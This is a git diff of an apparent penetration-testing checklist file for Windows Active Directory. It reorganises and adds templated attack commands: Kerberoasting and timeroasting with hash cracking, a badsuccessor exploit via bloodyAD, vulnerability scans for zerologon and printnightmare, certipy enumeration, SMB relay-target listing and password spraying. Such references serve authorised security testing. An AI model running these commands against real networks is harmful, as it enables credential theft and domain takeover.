@@ -3,13 +3,16 @@ checklist["windows_ad"] = [
         chapter: "1. Preparation",
         checks: [
             {
-                title: "krb5.conf + hosts (netexec)",
+                title: "krb5.conf, hosts file, smb signing disabled hosts",
                 description: "Generate a krb5.conf file and a hosts file for kerberos authentication using nxc.",
                 code: `# 1. Generate a record for the /etc/hosts file (appends it)
 nxc smb {{RHOST}} --generate-hosts-file /etc/hosts
 
 # 2. Generate a krb5.conf file for kerberos authentication
 nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
+
+# 3. Retrieve all hosts with smb-signing disabled
+nxc smb {{RHOST}} --gen-relay-list relay_list.txt
 `,
                 code_language: bash,
             },
@@ -342,7 +345,48 @@ nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`,
         chapter: "4. AD status : valid low-priviliged user",
         checks: [
             {
-                title: "bloodhound-python & nxc ldap",
+                title: "Multiple - nxc - quick-win vulnerability checks",
+                description: "Checks for multiple vulnerabilities in the Active Directory environment using nxc (DOES NOT EXPLOIT IT).",
+                code: `# 1. check for multiple vulnerabilities in the AD environment (use latest version of nxc)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M smbghost -M ms17-010 -M coerce_plus
+
+# 2. badsuccessor - atleast one Windows Server 2025 domain controller REQUIRED
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor
+
+# 2A. exploit example
+bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa
+`,
+                code_language: bash,
+            },
+            {
+                title: "Multiple - certipy (AD CS enumeration)",
+                description: "Use certipy to check for certificate-based attacks and enumeration.",
+                code: `# 1. Enumerate all available certificate templates in the domain
+certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
+
+# 2. in case you get an SSL error
+certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled -ldap-scheme ldap -ldap-port 389 -no-ldap-signing -no-ldap-channel-binding -ldap-simple-auth`,
+                code_language: bash,
+            },
+            {
+                title: "Multiple - Kerberoasting",
+                description: "Finds service accounts with SPNs, grabs TGS tickets for cracking (Kerberoasting).",
+                code: `# 1. retrieve all - KERBEROAST - able accounts from the domain
+GetUserSPNs.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}' -dc-ip {{RHOST}} -request -outputfile hashes.kerberoast
+
+# 2. utilizing nxc
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --kerberoast kerberoast.txt`,
+                code_language: bash,
+            },
+            {
+                title: "Multiple - enum4linux (authenticated)",
+                description: "Use enum4linux to enumerate information from Windows and Samba systems.",
+                code: `# 1. run enum4linux with authentication
+enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
+                code_language: bash,
+            },
+            {
+                title: "LDAP - bloodhound-python & nxc ldap",
                 description: "Gather information about the Active Directory environment using bloodhound-python and visualize it with bloodhound-ce.",
                 code: `# 1. OPTION 1: bloodhound ingestor bloodhound-python (bloodhound-ce)
 bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
@@ -352,7 +396,7 @@ nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSW
                 code_language: bash,
             },
             {
-                title: "bloody-ad - view writable attributes",
+                title: "LDAP - bloody-ad",
                 description: "View writable attributes in the Active Directory environment using bloody-ad.",
                 code: `# 1. view writable attributes
 bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} get writable --detail
@@ -363,7 +407,7 @@ bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HO
                 code_language: bash,
             },
             {
-                title: "ldapdomaindump - LDAP domain enumeration",
+                title: "LDAP - ldapdomaindump",
                 description: "Gather LDAP information using ldapdomaindump.",
                 code: `# 1. Collect all data from a domain using ldapdomaindump
 # 1A. Make sure you have the domain, in this case domain.local, saved in your /etc/hosts folder
@@ -384,24 +428,7 @@ ldapdomaindump -u '{{DOMAIN}}'.'{{ROOTDNS}}'\\\\'{{USERNAME}}' -p '{{PASSWORD}}'
                 code_language: bash,
             },
             {
-                title: "GetUserSPNs.py - Kerberoasting",
-                description: "Finds service accounts with SPNs, grabs TGS tickets for cracking (Kerberoasting).",
-                code: `# 1. retrieve all - KERBEROAST - able accounts from the domain
-GetUserSPNs.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}' -dc-ip {{RHOST}} -request -outputfile hashes.kerberoast
-
-# 2. utilizing nxc
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --kerberoast kerberoast.txt`,
-                code_language: bash,
-            },
-            {
-                title: "nxc - quick-win vulnerability checks",
-                description: "Checks for multiple vulnerabilities in the Active Directory environment using nxc (DOES NOT EXPLOIT IT).",
-                code: `# 1. check for multiple vulnerabilities in the AD environment (use latest version of nxc)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M smbghost -M ms17-010 -M coerce_plus`,
-                code_language: bash,
-            },
-            {
-                title: "nxc, smbclient & smbcacls - authenticated share enumeration",
+                title: "SMB - nxc, smbclient & smbcacls - authenticated share enumeration",
                 description: "Utilize nxc to connect to SMB shares on the target system and enumerate available shares and their contents.",
                 code: `##### NXC
 # 1. try listing the shares with an authenticated session
@@ -432,24 +459,7 @@ put <file.txt>
                 code_language: bash,
             },
             {
-                title: "certipy - AD CS enumeration",
-                description: "Use certipy to check for certificate-based attacks and enumeration.",
-                code: `# 1. Enumerate all available certificate templates in the domain
-certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
-
-# 2. in case you get an SSL error
-certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled -ldap-scheme ldap -ldap-port 389 -no-ldap-signing -no-ldap-channel-binding -ldap-simple-auth`,
-                code_language: bash,
-            },
-            {
-                title: "enum4linux - Authenticated enumeration",
-                description: "Use enum4linux to enumerate information from Windows and Samba systems.",
-                code: `# 1. run enum4linux with authentication
-enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
-                code_language: bash,
-            },
-            {
-                title: "mssqlclient.py - MSSQL enumeration & exploitation",
+                title: "MSSQL - mssqlclient.py - MSSQL enumeration & exploitation",
                 description: "Use mssqlclient.py to perform mssql enumeration",
                 code: `# 1. connect to a remote host
 mssqlclient.py -windows-auth '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}}
@@ -513,7 +523,7 @@ EXEC ('SELECT 1') AT [SQL07]
                 code_language: bash,
             },
             {
-                title: "adidnsdump - dns enumeration",
+                title: "DNS - adidnsdump",
                 description: "Use adidnsdump to dump the DNS records of the domain.",
                 code: `# 1. dump all DNS records, outfile to CSV
 adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv`,
@@ -525,17 +535,7 @@ adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile d
         chapter: "5. AD status : valid low-priviliged user (more edge-case)",
         checks: [
             {
-                title: "timeroasting (nxc)",
-                description: "Utilize nxc to perform a timeroasting attack, which involves requesting TGTs with a future timestamp to bypass certain security controls and obtain valid Kerberos tickets.",
-                code: `# 1. perform a timeroasting attack using nxc
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
-
-# 2. crack the hashes using hashcat
-hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
-                code_language: bash,
-            },
-            {
-                title: "pre2k (nxc, pre2k)",
+                title: "Multiple - (nxc, pre2k)",
                 description: "Identify pre-created computer accounts in the Active Directory environment and retrieve their credentials using nxc or the pre2k script.",
                 code: `##### OPTION 1 (nxc):
 # 1. use nxc to check for pre-created computer accounts and retrieve their credentials (if any)
@@ -562,20 +562,30 @@ nxc smb {{RHOST}} -u '<RETRIEVED_ACCOUNT>' -p 'Password@123'
 `,
                 code_language: bash,
             },
+            {
+                title: "NTP - timeroasting (nxc)",
+                description: "Utilize nxc to perform a timeroasting attack, which involves requesting TGTs with a future timestamp to bypass certain security controls and obtain valid Kerberos tickets.",
+                code: `# 1. perform a timeroasting attack using nxc
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
+
+# 1B. crack the hashes using hashcat
+hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
+                code_language: bash,
+            },
         ]
     },
     {
         chapter: "6. AD status : stuck on a low-privileged user",
         checks: [
             {
-                title: "nxc - password spraying (all combos)",
+                title: "Multiple - nxc - password spraying (all combos)",
                 description: "Check all username and password combinations with nxc against SMB shares on the target system.",
                 code: `# 1. nxc - password spraying
 nxc smb {{RHOST}} -u users.txt -p users.txt`,
                 code_language: bash,
             },
             {
-                title: "nxc - share enumeration per user",
+                title: "Multiple - nxc - share enumeration per user",
                 description: "Check if you can access any other shares with your user(s) using nxc.",
                 code: `# 1. check if you can access any other shares with your user(s)
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares
@@ -585,7 +595,7 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M spider_plus`,
                 code_language: bash,
             },
             {
-                title: "ldapdomaindump - review LDAP attributes",
+                title: "LDAP - ldapdomaindump (review LDAP attributes)",
                 description: "Double check all the LDAP information using ldapdomaindump.",
                 code: `# 1. use bat to read all the json files in the ldapdomaindump output folder
 bat '*.json'`,
